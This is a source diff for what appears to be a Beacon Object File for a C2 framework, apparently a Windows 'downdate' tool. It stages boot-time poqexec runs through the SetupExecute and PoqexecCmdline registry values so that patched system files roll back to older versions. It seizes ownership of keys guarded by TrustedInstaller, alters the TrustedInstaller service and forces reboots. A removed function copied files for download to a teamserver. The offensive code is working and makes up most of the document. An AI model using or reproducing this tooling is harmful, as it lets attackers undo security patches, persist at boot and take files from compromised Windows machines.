@@ -114,6 +114,8 @@ DLLIMP LONG WINAPI ADVAPI32$RegDeleteKeyA(HKEY, LPCSTR);
 DLLIMP LONG WINAPI ADVAPI32$RegDeleteValueA(HKEY, LPCSTR);
 DLLIMP LONG WINAPI ADVAPI32$RegSetKeySecurity(HKEY, DWORD, void *);
 DLLIMP LONG WINAPI ADVAPI32$RegGetKeySecurity(HKEY, DWORD, void *, DWORD *);
+DLLIMP BOOL WINAPI ADVAPI32$ConvertStringSidToSidA(LPCSTR, void **);
+DLLIMP void *WINAPI KERNEL32$LocalFree(void *);
 DLLIMP BOOL WINAPI ADVAPI32$GetSecurityDescriptorDacl(void *, int *, void **, int *);
 DLLIMP BOOL WINAPI ADVAPI32$InitializeAcl(void *, DWORD, DWORD);
 DLLIMP BOOL WINAPI ADVAPI32$AddAccessDeniedAce(void *, DWORD, DWORD, void *);
@@ -206,7 +208,10 @@ DLLIMP LONG WINAPI NTDLL$RtlGetVersion(OSVERSIONINFOW *);
 #define DACL_SEC_INFO 4u
 
 #define MAX_PAIRS 16
+#define MAX_COLLECT 64
 #define MAX_CANDS 32
+#define F_COL_FIND 512
+#define F_COL_ALL 1024
 
 #define uout(...) BeaconPrintf(CALLBACK_OUTPUT, __VA_ARGS__)
 
@@ -403,18 +408,102 @@ static int reg_write_sz(HKEY root, const char *sub, const char *name, const char
     return rc == 0;
 }
 
+/* SideBySide\Configuration ACL is TrustedInstaller-owned; SYSTEM/Administrators only have ReadKey by default.
+ * Temporarily take ownership + grant FullControl DACL to Administrators/SYSTEM, then restore exact original SD. */
+static int open_sxs_elevated(HKEY root, const char *sub, DWORD access, HKEY *out_h, BYTE **saved_sd, DWORD *saved_len) {
+    *saved_sd = NULL; *saved_len = 0;
+    enable_priv("SeTakeOwnershipPrivilege");
+    enable_priv("SeRestorePrivilege");
+    enable_priv("SeBackupPrivilege");
+
+    if (ADVAPI32$RegOpenKeyExA(root, sub, 0, access, out_h) == 0 && *out_h) return 1;
+
+    /* Backup original self-relative SD (owner + DACL) for exact restoration */
+    HKEY hr = NULL;
+    DWORD need = 0;
+    if (ADVAPI32$RegOpenKeyExA(root, sub, 0, 0x00020000u /* READ_CONTROL */, &hr) == 0) {
+        ADVAPI32$RegGetKeySecurity(hr, 1u | 4u, NULL, &need);
+        if (need >= 16 && need <= 65536) {
+            *saved_sd = (BYTE *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, need);
+            if (*saved_sd) {
+                *saved_len = need;
+                if (ADVAPI32$RegGetKeySecurity(hr, 1u | 4u, *saved_sd, saved_len) != 0) {
+                    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, *saved_sd);
+                    *saved_sd = NULL; *saved_len = 0;
+                }
+            }
+        }
+        ADVAPI32$RegCloseKey(hr);
+    }
+
+    void *adminSid = NULL, *sysSid = NULL;
+    ADVAPI32$ConvertStringSidToSidA("S-1-5-32-544", &adminSid);
+    ADVAPI32$ConvertStringSidToSidA("S-1-5-18", &sysSid);
+    char obj[300];
+    dd_copy(obj, "MACHINE\\", sizeof(obj));
+    dd_append(obj, sub, sizeof(obj));
+
+    if (adminSid) ADVAPI32$SetNamedSecurityInfoA(obj, 4 /* SE_REGISTRY_KEY */, 1u /* OWNER */, adminSid, NULL, NULL, NULL);
+
+    BYTE aclb[256];
+    dd_memset(aclb, 0, sizeof(aclb));
+    if (ADVAPI32$InitializeAcl(aclb, sizeof(aclb), 2 /* ACL_REVISION */)) {
+        if (adminSid) ADVAPI32$AddAccessAllowedAce(aclb, 2, 0x10000000u /* GENERIC_ALL */, adminSid);
+        if (sysSid) ADVAPI32$AddAccessAllowedAce(aclb, 2, 0x10000000u, sysSid);
+        ADVAPI32$SetNamedSecurityInfoA(obj, 4, 4u /* DACL */, NULL, NULL, aclb, NULL);
+    }
+
+    LONG lrc = ADVAPI32$RegOpenKeyExA(root, sub, 0, access | 0x00080000u | 0x00040000u, out_h);
+    if (adminSid) KERNEL32$LocalFree(adminSid);
+    if (sysSid) KERNEL32$LocalFree(sysSid);
+    return (lrc == 0 && *out_h) ? 1 : 0;
+}
+
+static void close_sxs_restore(HKEY root, const char *sub, HKEY h, BYTE *saved_sd, DWORD saved_len) {
+    (void)root; (void)sub; (void)saved_len;
+    enable_priv("SeRestorePrivilege");
+    enable_priv("SeTakeOwnershipPrivilege");
+    if (h) {
+        LONG rc1 = -1;
+        if (saved_sd) rc1 = ADVAPI32$RegSetKeySecurity(h, 4u /* DACL only */, saved_sd);
+        ADVAPI32$RegCloseKey(h);
+        if (saved_sd) {
+            void *owner = NULL; int def = 0;
+            if (ADVAPI32$GetSecurityDescriptorOwner(saved_sd, &owner, &def) && owner) {
+                char obj[320];
+                dd_copy(obj, "MACHINE\\", sizeof(obj));
+                dd_append(obj, sub, sizeof(obj));
+                DWORD rc2 = ADVAPI32$SetNamedSecurityInfoA(obj, 4 /* SE_REGISTRY_KEY */, 1u /* OWNER */, owner, NULL, NULL, NULL);
+                if (rc1 != 0 || rc2 != 0) uout("[!] Registry SD restore note: dacl rc=%ld, owner rc=%lu\n", (long)rc1, (unsigned long)rc2);
+            }
+        }
+    }
+    if (saved_sd) KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, saved_sd);
+}
+
 static int reg_write_multisz(HKEY root, const char *sub, const char *name, const char *val) {
     size_t n = dd_strlen(val);
-    DWORD bytes = (DWORD)(2 * n + 4);
+    DWORD bytes = (DWORD)(n + 2);
     BYTE *w = (BYTE *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, bytes);
     if (!w) return 0;
-    for (size_t i = 0; i < n; i++) { w[2 * i] = (BYTE)val[i]; w[2 * i + 1] = 0; }
+    dd_memcpy(w, val, n);
+    w[n] = 0; w[n + 1] = 0;
     HKEY h = NULL;
     LONG rc = ADVAPI32$RegCreateKeyExA(root, sub, 0, NULL, 0, KEY_WRITE, NULL, &h, NULL);
+    LONG create_rc = rc;
     if (rc == 0) {
         rc = ADVAPI32$RegSetValueExA(h, name, 0, REG_MULTI_SZ, w, bytes);
         ADVAPI32$RegCloseKey(h);
+        if (rc == 0) { KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, w); return 1; }
     }
+    /* Fallback: take temporary ownership/FullControl (needed on SideBySide\Configuration under TrustedInstaller ACL) */
+    BYTE *saved_sd = NULL; DWORD saved_len = 0;
+    int elev = open_sxs_elevated(root, sub, KEY_WRITE, &h, &saved_sd, &saved_len);
+    if (elev) {
+        rc = ADVAPI32$RegSetValueExA(h, name, 0, REG_MULTI_SZ, w, bytes);
+        close_sxs_restore(root, sub, h, saved_sd, saved_len);
+    }
+    if (rc != 0) uout("[!] reg_write_multisz diag %s: create_rc=%ld set_rc=%ld elev=%d final_rc=%ld\n", sub, create_rc, create_rc == 0 ? rc : rc, elev, rc);
     KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, w);
     return rc == 0;
 }
@@ -430,6 +519,58 @@ static void ensure_dir(const char *path) {
         }
     }
     KERNEL32$CreateDirectoryA(tmp, NULL);
+}
+
+/* Append a native NT command to HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\SetupExecute (REG_MULTI_SZ).
+ * smss.exe executes SetupExecute entries in native NT mode early at boot (poqexec is a native image and
+ * cannot be launched from Win32 mode). Existing entries are preserved. */
+/* Write PoqexecCmdline under HKLM\COMPONENTS\Configuration using an opened parent hive handle
+ * (RegCreateKeyEx on "COMPONENTS\..." directly from HKEY_LOCAL_MACHINE can fail with ERROR_INVALID_PARAMETER). */
+static int reg_write_components_poq(const char *val) {
+    const char *hkey_name = "COMPONENTS";
+    HKEY ph = NULL;
+    if (ADVAPI32$RegOpenKeyExA(HKEY_LOCAL_MACHINE, hkey_name, 0, KEY_READ | KEY_WRITE, &ph) != 0 || !ph) return 0;
+    HKEY h = NULL;
+    LONG rc = ADVAPI32$RegCreateKeyExA(ph, "Configuration", 0, NULL, 0, KEY_WRITE, NULL, &h, NULL);
+    ADVAPI32$RegCloseKey(ph);
+    if (rc != 0 || !h) return 0;
+    /* RegSetValueExA expects ANSI MULTI_SZ and converts to UTF-16 itself */
+    size_t n = dd_strlen(val);
+    DWORD bytes = (DWORD)(n + 2);
+    char *w = (char *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, bytes);
+    if (!w) { ADVAPI32$RegCloseKey(h); return 0; }
+    dd_memcpy(w, val, n);
+    w[n] = 0; w[n + 1] = 0;
+    rc = ADVAPI32$RegSetValueExA(h, "PoqexecCmdline", 0, REG_MULTI_SZ, (const BYTE *)w, bytes);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, w);
+    ADVAPI32$RegCloseKey(h);
+    return rc == 0 ? 1 : 0;
+}
+
+static int reg_add_setup_execute(const char *cmdline) {
+    const char *sub = "SYSTEM\\CurrentControlSet\\Control\\Session Manager";
+    HKEY h = NULL;
+    if (ADVAPI32$RegOpenKeyExA(HKEY_LOCAL_MACHINE, sub, 0, KEY_READ | KEY_WRITE, &h) != 0 || !h) return 0;
+    /* RegQueryValueExA / RegSetValueExA exchange ANSI MULTI_SZ (convert UTF-16 on their own). */
+    size_t n = dd_strlen(cmdline);
+    DWORD alloc_bytes = 32768 + (DWORD)(n + 4);
+    char *w = (char *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, alloc_bytes);
+    if (!w) { ADVAPI32$RegCloseKey(h); return 0; }
+    DWORD cb = alloc_bytes - (DWORD)(n + 4);
+    DWORD type = 0;
+    LONG rc = ADVAPI32$RegQueryValueExA(h, "SetupExecute", NULL, &type, (BYTE *)w, &cb);
+    if (rc != 0 || cb < 2 || type != REG_MULTI_SZ) cb = 0;
+    size_t used = cb;
+    while (used > 0 && w[used - 1] == 0) used--;
+    if (used > 0) w[used++] = 0; /* separator after last existing string */
+    dd_memcpy(w + used, cmdline, n);
+    w[used + n] = 0;
+    w[used + n + 1] = 0;
+    DWORD bytes = (DWORD)(used + n + 2);
+    rc = ADVAPI32$RegSetValueExA(h, "SetupExecute", 0, REG_MULTI_SZ, (const BYTE *)w, bytes);
+    ADVAPI32$RegCloseKey(h);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, w);
+    return rc == 0 ? 1 : 0;
 }
 
 /* Returns 0 on success or Win32 error (GetLastError) on write failure */
@@ -483,11 +624,19 @@ static int set_ti_start(DWORD start_type, DWORD *prev_start) {
     HANDLE svc = ADVAPI32$OpenServiceA(scm, "TrustedInstaller", SERVICE_CHANGE_CONFIG | SERVICE_QUERY_CONFIG);
     if (!svc) { ADVAPI32$CloseServiceHandle(scm); return 0; }
     if (prev_start) {
-        BYTE qbuf[256];
-        DWORD need = 0;
-        dd_memset(qbuf, 0, sizeof(qbuf));
-        if (ADVAPI32$QueryServiceConfigA(svc, qbuf, sizeof(qbuf), &need))
-            *prev_start = *(DWORD *)(qbuf + 4); /* SERVICE_CONFIG.dwStartType is second DWORD (after dwServiceType) */
+        DWORD rstart = 0;
+        if (reg_read_dword(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\TrustedInstaller", "Start", &rstart) && rstart >= 1 && rstart <= 4)
+            *prev_start = rstart;
+        else {
+            BYTE qbuf[256];
+            DWORD need = 0;
+            dd_memset(qbuf, 0, sizeof(qbuf));
+            if (ADVAPI32$QueryServiceConfigA(svc, qbuf, sizeof(qbuf), &need))
+                *prev_start = *(DWORD *)(qbuf + 4);
+            else
+                *prev_start = 2;
+        }
+        if (*prev_start < 1 || *prev_start > 4) *prev_start = 2;
     }
     BOOL ok = ADVAPI32$ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, start_type, SERVICE_NO_CHANGE,
                                            NULL, NULL, NULL, NULL, NULL, NULL, NULL);
@@ -521,9 +670,27 @@ static int register_pending_keys(const char *xml_path, int no_ti) {
 
     if (reg_write_multisz(HKEY_LOCAL_MACHINE, "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\SideBySide\\Configuration",
                           "PoqexecCmdline", cmdline)) {
-        uout("[+] Registered PoqexecCmdline: %s\n", cmdline);
+        uout("[+] Registered PoqexecCmdline (SideBySide\\Configuration): %s\n", cmdline);
     } else {
-        uout("[-] Failed to write PoqexecCmdline registry value\n");
+        uout("[-] Failed to write PoqexecCmdline (SideBySide\\Configuration)\n");
+        ok = 0;
+    }
+    /* Windows 11 24H2+/25H2 CBS Startup reads PoqexecCmdline from HKLM\COMPONENTS\Configuration */
+    if (reg_write_components_poq(cmdline)) {
+        uout("[+] Registered PoqexecCmdline (COMPONENTS\\Configuration)\n");
+    } else {
+        uout("[!] Optional COMPONENTS\\Configuration PoqexecCmdline not written (non-fatal; SideBySide + SetupExecute set)\n");
+    }
+    /* poqexec.exe is a native NT image ("cannot be run in Win32 mode") — register directly in SetupExecute
+     * so smss.exe runs it in native mode before CBS/TiWorker startup touches servicing state. */
+    char se_cmd[960];
+    dd_copy(se_cmd, win, sizeof(se_cmd));
+    dd_append(se_cmd, "\\System32\\poqexec.exe /display_progress /noreboot \\??\\", sizeof(se_cmd));
+    dd_append(se_cmd, xml_path, sizeof(se_cmd));
+    if (reg_add_setup_execute(se_cmd)) {
+        uout("[+] Added poqexec to SetupExecute (native smss launch): %s\n", se_cmd);
+    } else {
+        uout("[-] Failed to write SetupExecute\n");
         ok = 0;
     }
 
@@ -534,14 +701,13 @@ static int register_pending_keys(const char *xml_path, int no_ti) {
         uout("[-] RegLoadKey(HKLM\\COMPONENTS) failed (rc=%ld). Aborting identifier write.\n", (long)lrc);
         return 0;
     }
-    /* Build UTF-16LE ASCII identifier + single trailing zero byte exactly like upstream (2*32+1 = 65 bytes) */
-    BYTE idbuf[65];
+    /* 32 WCHARs in UTF-16LE = 64 bytes (no extra trailing byte: odd byte count fails RtlAllocateLUnicodeString parity check) */
+    BYTE idbuf[64];
     const char *id = PENDING_ID;
     for (int i = 0; i < 32; i++) { idbuf[2 * i] = (BYTE)id[i]; idbuf[2 * i + 1] = 0; }
-    idbuf[64] = 0;
     HKEY ch = NULL;
     if (ADVAPI32$RegOpenKeyExA(HKEY_LOCAL_MACHINE, "COMPONENTS", 0, KEY_SET_VALUE, &ch) == 0) {
-        LONG rc = ADVAPI32$RegSetValueExA(ch, "PendingXmlIdentifier", 0, REG_BINARY, idbuf, 65);
+        LONG rc = ADVAPI32$RegSetValueExA(ch, "PendingXmlIdentifier", 0, REG_BINARY, idbuf, 64);
         ADVAPI32$RegCloseKey(ch);
         if (rc == 0) uout("[+] Set HKLM\\COMPONENTS\\PendingXmlIdentifier\n");
         else { uout("[-] Failed to set PendingXmlIdentifier (rc=%ld)\n", (long)rc); ok = 0; }
@@ -865,7 +1031,12 @@ static int do_stage(Pair *pairs, int npairs, int flags, int reboot_timeout, cons
         if (pairs[i].has_dver) ver_str(pairs[i].dms, pairs[i].dls, dv, sizeof(dv)); else dd_copy(dv, "?", sizeof(dv));
         uout("[*] Plan: %s  (%s)  ->  %s  (%s)\n", pairs[i].res, sv, pairs[i].dst, dv);
         if (pairs[i].has_sver && pairs[i].has_dver) {
-            if (pairs[i].sms > pairs[i].dms || (pairs[i].sms == pairs[i].dms && pairs[i].sls >= pairs[i].dls)) {
+            unsigned int sb = (pairs[i].sls >> 16) & 0xffffu, su = pairs[i].sls & 0xffffu;
+            unsigned int db = (pairs[i].dls >> 16) & 0xffffu, du = pairs[i].dls & 0xffffu;
+            int not_older = 0;
+            if (sb >= 10000u && db >= 10000u) not_older = (sb > db || (sb == db && su >= du)) ? 1 : 0;
+            else not_older = (pairs[i].sms > pairs[i].dms || (pairs[i].sms == pairs[i].dms && pairs[i].sls >= pairs[i].dls)) ? 1 : 0;
+            if (not_older) {
                 if (!force) {
                     uout("[-] REFUSED: source version %s is not older than destination %s (pass --force to allow).\n", sv, dv);
                     return 0;
@@ -1010,8 +1181,9 @@ static int do_rollback(Pair *in_pairs, int in_count, int flags, int reboot_timeo
     int no_ti = (flags & F_NO_TI_START) != 0;
     int ok = register_pending_keys(xml_path, 1);
     if (!no_ti) {
-        DWORD prev = 3;
+        DWORD prev = 2;
         reg_read_dword(HKEY_LOCAL_MACHINE, "SOFTWARE\\downdate", "ti_start", &prev);
+        if (prev < 1 || prev > 4) prev = 2;
         if (set_ti_start(prev, NULL))
             uout("[+] Restored TrustedInstaller start type to %lu\n", (unsigned long)prev);
     }
@@ -1027,47 +1199,6 @@ static int do_rollback(Pair *in_pairs, int in_count, int flags, int reboot_timeo
         ADVAPI32$InitiateSystemShutdownA(NULL, (LPSTR)"Downdate rollback", (DWORD)reboot_timeout, 1, 1);
     }
     return 1;
-}
-
-static int do_collect(Pair *pairs, int npairs, const char *out_dir) {
-    if (npairs <= 0 || npairs > MAX_PAIRS) {
-        uout("[-] Collect needs 1..%d files (got %d)\n", MAX_PAIRS, npairs);
-        return 0;
-    }
-    ensure_dir("C:\\Users\\Public\\downdate-collect");
-    ensure_dir(out_dir);
-    int okc = 0;
-    for (int i = 0; i < npairs; i++) {
-        char outp[600];
-        dd_copy(outp, out_dir, sizeof(outp));
-        dd_append(outp, "\\", sizeof(outp));
-        dd_append(outp, basename_a(pairs[i].dst), sizeof(outp));
-        if (!file_exists(pairs[i].dst)) {
-            uout("[!] Skip missing file: %s\n", pairs[i].dst);
-            continue;
-        }
-        DWORD ms = 0, ls = 0;
-        char vs[40];
-        if (read_file_ver(pairs[i].dst, &ms, &ls)) ver_str(ms, ls, vs, sizeof(vs));
-        else dd_copy(vs, "unknown", sizeof(vs));
-
-        HANDLE hf = KERNEL32$CreateFileA(pairs[i].dst, GENERIC_READ, 1 /* FILE_SHARE_READ */ | 2 /* WRITE */ | 4 /* DELETE */,
-                                         NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-        DWORD fsz = 0;
-        if (hf != INVALID_HANDLE_VALUE) {
-            fsz = KERNEL32$GetFileSize(hf, NULL);
-            KERNEL32$CloseHandle(hf);
-        }
-        if (!KERNEL32$CopyFileA(pairs[i].dst, outp, 0)) {
-            uout("[!] CopyFile failed for %s (gle=%lu)\n", pairs[i].dst, (unsigned long)KERNEL32$GetLastError());
-            continue;
-        }
-        /* Line consumed by Python wrapper for automatic teamserver download */
-        uout("COLLECTED\t%s\t%s\t%lu\t%s\n", outp, pairs[i].dst, (unsigned long)fsz, vs);
-        okc++;
-    }
-    uout("[*] Collected %d/%d file(s) into %s\n", okc, npairs, out_dir);
-    return okc > 0;
 }
 
 static int do_spoof(const char *build_str, int ubr, int flags) {
@@ -1656,9 +1787,16 @@ static int ul_restore_dll(const char *dll_base, int verbose) {
 
 static void ul_del_reg_val(HKEY root, const char *sub, const char *val) {
     HKEY h = NULL;
-    if (ADVAPI32$RegCreateKeyExA(root, sub, 0, NULL, 0, KEY_WRITE, NULL, &h, NULL) == 0 && h) {
-        ADVAPI32$RegDeleteValueA(h, val);
+    LONG rc = ADVAPI32$RegCreateKeyExA(root, sub, 0, NULL, 0, KEY_WRITE, NULL, &h, NULL);
+    if (rc == 0 && h) {
+        rc = ADVAPI32$RegDeleteValueA(h, val);
         ADVAPI32$RegCloseKey(h);
+        if (rc == 0) return;
+    }
+    BYTE *saved_sd = NULL; DWORD saved_len = 0;
+    if (open_sxs_elevated(root, sub, KEY_WRITE, &h, &saved_sd, &saved_len)) {
+        ADVAPI32$RegDeleteValueA(h, val);
+        close_sxs_restore(root, sub, h, saved_sd, saved_len);
     }
 }
 
@@ -1837,6 +1975,12 @@ static int ul_strong_main(int dry, int light, int clear_pending) {
     /* Clear our leftover Deny ACLs/poqexec pending if requested */
     if (clear_pending) {
         ul_del_reg_val(HKEY_LOCAL_MACHINE, "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\SideBySide\\Configuration", "PoqexecCmdline");
+        ul_del_reg_val(HKEY_LOCAL_MACHINE, "COMPONENTS\\Configuration", "PoqexecCmdline");
+        HKEY seh = NULL;
+        if (ADVAPI32$RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Session Manager", 0, KEY_WRITE, &seh) == 0 && seh) {
+            ADVAPI32$RegDeleteValueA(seh, "SetupExecute");
+            ADVAPI32$RegCloseKey(seh);
+        }
         enable_priv("SeBackupPrivilege"); enable_priv("SeRestorePrivilege");
         LONG lrc = ADVAPI32$RegLoadKeyA(HKEY_LOCAL_MACHINE, "COMPONENTS", "C:\\Windows\\System32\\config\\COMPONENTS");
         if (lrc == 0 || lrc == 183) {
@@ -1877,6 +2021,430 @@ static int ul_strong_main(int dry, int light, int clear_pending) {
     return (ok_services == present_services && pol_clean) ? 1 : 0;
 }
 
+
+/* ---------------- SHA-256 (FIPS 180-4, pure C, no CRT) ---------------- */
+typedef struct {
+    uint32_t state[8];
+    uint64_t bitlen;
+    unsigned char data[64];
+    uint32_t datalen;
+} SHA256_CTX;
+
+static const uint32_t SHA256_K[64] = {
+    0x428a2f98, 0x71374491, 0xb5c0fbcf, 0xe9b5dba5, 0x3956c25b, 0x59f111f1, 0x923f82a4, 0xab1c5ed5,
+    0xd807aa98, 0x12835b01, 0x243185be, 0x550c7dc3, 0x72be5d74, 0x80deb1fe, 0x9bdc06a7, 0xc19bf174,
+    0xe49b69c1, 0xefbe4786, 0x0fc19dc6, 0x240ca1cc, 0x2de92c6f, 0x4a7484aa, 0x5cb0a9dc, 0x76f988da,
+    0x983e5152, 0xa831c66d, 0xb00327c8, 0xbf597fc7, 0xc6e00bf3, 0xd5a79147, 0x06ca6351, 0x14292967,
+    0x27b70a85, 0x2e1b2138, 0x4d2c6dfc, 0x53380d13, 0x650a7354, 0x766a0abb, 0x81c2c92e, 0x92722c85,
+    0xa2bfe8a1, 0xa81a664b, 0xc24b8b70, 0xc76c51a3, 0xd192e819, 0xd6990624, 0xf40e3585, 0x106aa070,
+    0x19a4c116, 0x1e376c08, 0x2748774c, 0x34b0bcb5, 0x391c0cb3, 0x4ed8aa4a, 0x5b9cca4f, 0x682e6ff3,
+    0x748f82ee, 0x78a5636f, 0x84c87814, 0x8cc70208, 0x90befffa, 0xa4506ceb, 0xbef9a3f7, 0xc67178f2
+};
+
+static uint32_t rotr32(uint32_t x, uint32_t n) { return (x >> n) | (x << (32 - n)); }
+
+static void sha256_transform(SHA256_CTX *ctx, const unsigned char *block) {
+    uint32_t m[64];
+    uint32_t a, b, c, d, e, f, g, h, t1, t2;
+    for (int i = 0; i < 16; i++) {
+        m[i] = ((uint32_t)block[i * 4] << 24) | ((uint32_t)block[i * 4 + 1] << 16) |
+               ((uint32_t)block[i * 4 + 2] << 8) | (uint32_t)block[i * 4 + 3];
+    }
+    for (int i = 16; i < 64; i++) {
+        uint32_t s0 = rotr32(m[i - 15], 7) ^ rotr32(m[i - 15], 18) ^ (m[i - 15] >> 3);
+        uint32_t s1 = rotr32(m[i - 2], 17) ^ rotr32(m[i - 2], 19) ^ (m[i - 2] >> 10);
+        m[i] = m[i - 16] + s0 + m[i - 7] + s1;
+    }
+    a = ctx->state[0]; b = ctx->state[1]; c = ctx->state[2]; d = ctx->state[3];
+    e = ctx->state[4]; f = ctx->state[5]; g = ctx->state[6]; h = ctx->state[7];
+    for (int i = 0; i < 64; i++) {
+        uint32_t S1 = rotr32(e, 6) ^ rotr32(e, 11) ^ rotr32(e, 25);
+        uint32_t ch = (e & f) ^ ((~e) & g);
+        uint32_t S0 = rotr32(a, 2) ^ rotr32(a, 13) ^ rotr32(a, 22);
+        uint32_t maj = (a & b) ^ (a & c) ^ (b & c);
+        t1 = h + S1 + ch + SHA256_K[i] + m[i];
+        t2 = S0 + maj;
+        h = g; g = f; f = e; e = d + t1; d = c; c = b; b = a; a = t1 + t2;
+    }
+    ctx->state[0] += a; ctx->state[1] += b; ctx->state[2] += c; ctx->state[3] += d;
+    ctx->state[4] += e; ctx->state[5] += f; ctx->state[6] += g; ctx->state[7] += h;
+}
+
+static void sha256_init(SHA256_CTX *ctx) {
+    ctx->datalen = 0; ctx->bitlen = 0;
+    ctx->state[0] = 0x6a09e667; ctx->state[1] = 0xbb67ae85; ctx->state[2] = 0x3c6ef372; ctx->state[3] = 0xa54ff53a;
+    ctx->state[4] = 0x510e527f; ctx->state[5] = 0x9b05688c; ctx->state[6] = 0x1f83d9ab; ctx->state[7] = 0x5be0cd19;
+}
+
+static void sha256_update(SHA256_CTX *ctx, const unsigned char *data, uint32_t len) {
+    for (uint32_t i = 0; i < len; i++) {
+        ctx->data[ctx->datalen++] = data[i];
+        if (ctx->datalen == 64) {
+            sha256_transform(ctx, ctx->data);
+            ctx->bitlen += 512;
+            ctx->datalen = 0;
+        }
+    }
+}
+
+static void sha256_final(SHA256_CTX *ctx, char out_hex[65]) {
+    uint32_t i = ctx->datalen;
+    ctx->data[i++] = 0x80;
+    if (i > 56) {
+        while (i < 64) ctx->data[i++] = 0;
+        sha256_transform(ctx, ctx->data);
+        i = 0;
+    }
+    while (i < 56) ctx->data[i++] = 0;
+    ctx->bitlen += (uint64_t)ctx->datalen * 8;
+    for (int j = 7; j >= 0; j--) ctx->data[56 + (7 - j)] = (unsigned char)((ctx->bitlen >> (j * 8)) & 0xff);
+    sha256_transform(ctx, ctx->data);
+    const char *hex = "0123456789abcdef";
+    for (i = 0; i < 32; i++) {
+        unsigned char b = (ctx->state[i >> 2] >> ((3 - (i & 3)) * 8)) & 0xff;
+        out_hex[i * 2] = hex[b >> 4];
+        out_hex[i * 2 + 1] = hex[b & 0xf];
+    }
+    out_hex[64] = 0;
+}
+
+static int str_contains_ci(const char *hay, const char *needle) {
+    if (!needle || !needle[0]) return 1;
+    size_t nl = dd_strlen(needle);
+    for (size_t i = 0; hay[i]; i++) {
+        size_t k = 0;
+        while (k < nl && hay[i + k]) {
+            int a = hay[i + k], b = needle[k];
+            if (a >= 'A' && a <= 'Z') a += 32;
+            if (b >= 'A' && b <= 'Z') b += 32;
+            if (a != b) break;
+            k++;
+        }
+        if (k == nl) return 1;
+    }
+    return 0;
+}
+
+static int ends_with_ci(const char *s, const char *suffix) {
+    size_t ls = dd_strlen(s), lf = dd_strlen(suffix);
+    if (lf > ls) return 0;
+    return dd_icmp(s + ls - lf, suffix) == 0 ? 1 : 0;
+}
+
+/* Strong copy using SeBackupPrivilege + 0x02000000u + full sharing, computing SHA-256 on read. */
+static int dd_strong_copy(const char *src, const char *dst, DWORD *out_bytes, char out_sha[65], BYTE *buf64k) {
+    HANDLE hf = KERNEL32$CreateFileA(src, GENERIC_READ, 7 /* SHARE_READ|WRITE|DELETE */, NULL, OPEN_EXISTING,
+                            0x02000000u | 0x08000000 /* SEQUENTIAL_SCAN */, NULL);
+    if (hf == INVALID_HANDLE_VALUE) {
+        char ntpath[600];
+        dd_copy(ntpath, "\\\\?\\", sizeof(ntpath));
+        dd_append(ntpath, src, sizeof(ntpath));
+        hf = KERNEL32$CreateFileA(ntpath, GENERIC_READ, 7, NULL, OPEN_EXISTING, 0x02000000u, NULL);
+    }
+    if (hf == INVALID_HANDLE_VALUE) {
+        uout("[!] Cannot open source %s (gle=%lu)\n", src, (unsigned long)KERNEL32$GetLastError());
+        return 0;
+    }
+    HANDLE out = KERNEL32$CreateFileA(dst, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (out == INVALID_HANDLE_VALUE) {
+        uout("[!] Cannot create staging file %s (gle=%lu)\n", dst, (unsigned long)KERNEL32$GetLastError());
+        KERNEL32$CloseHandle(hf);
+        return 0;
+    }
+    SHA256_CTX sctx;
+    sha256_init(&sctx);
+    DWORD total = 0, r = 0, w = 0;
+    int ok = 1;
+    while (total < (240u * 1024u * 1024u)) {
+        r = 0;
+        if (!KERNEL32$ReadFile(hf, buf64k, 65536, &r, NULL)) { ok = 0; break; }
+        if (r == 0) break;
+        sha256_update(&sctx, buf64k, r);
+        if (!KERNEL32$WriteFile(out, buf64k, r, &w, NULL) || w != r) { ok = 0; break; }
+        total += w;
+    }
+    KERNEL32$CloseHandle(out);
+    KERNEL32$CloseHandle(hf);
+    if (!ok) {
+        uout("[!] Read/write failed mid-copy for %s after %lu bytes\n", src, (unsigned long)total);
+        return 0;
+    }
+    sha256_final(&sctx, out_sha);
+    if (out_bytes) *out_bytes = total;
+    return 1;
+}
+
+static void make_col_outname(const char *outdir, const char *src, DWORD ms, DWORD ls, int with_ver, char *outp, size_t cap) {
+    dd_copy(outp, outdir, cap);
+    dd_append(outp, "\\", cap);
+    const char *bn = basename_a(src);
+    if (!with_ver) { dd_append(outp, bn, cap); return; }
+    if (with_ver == 2) {
+        char stem[64], ext[16];
+        dd_copy(stem, bn, sizeof(stem)); ext[0] = 0;
+        char *dot = NULL;
+        for (size_t i = 0; stem[i]; i++) if (stem[i] == '.') dot = stem + i;
+        if (dot) { dd_copy(ext, dot, sizeof(ext)); *dot = 0; }
+        dd_append(outp, stem, cap); dd_append(outp, "_pf", cap); dd_append(outp, ext, cap);
+        return;
+    }
+    char stem[64], ext[16];
+    dd_copy(stem, bn, sizeof(stem));
+    ext[0] = 0;
+    char *dot = NULL;
+    for (size_t i = 0; stem[i]; i++) if (stem[i] == '.') dot = stem + i;
+    if (dot) {
+        dd_copy(ext, dot, sizeof(ext));
+        *dot = 0;
+    }
+    dd_append(outp, stem, cap);
+    dd_append(outp, "_", cap);
+    char vs[48];
+    ver_str(ms, ls, vs, sizeof(vs));
+    dd_append(outp, vs, cap);
+    dd_append(outp, ext, cap);
+}
+
+/* Search WinSxS once for a specific file name; collect up to MAX_CANDS distinct versions (or newest/oldest). */
+static int find_in_winssx(const char *filename, Cand *out, int max_out, int want_all) {
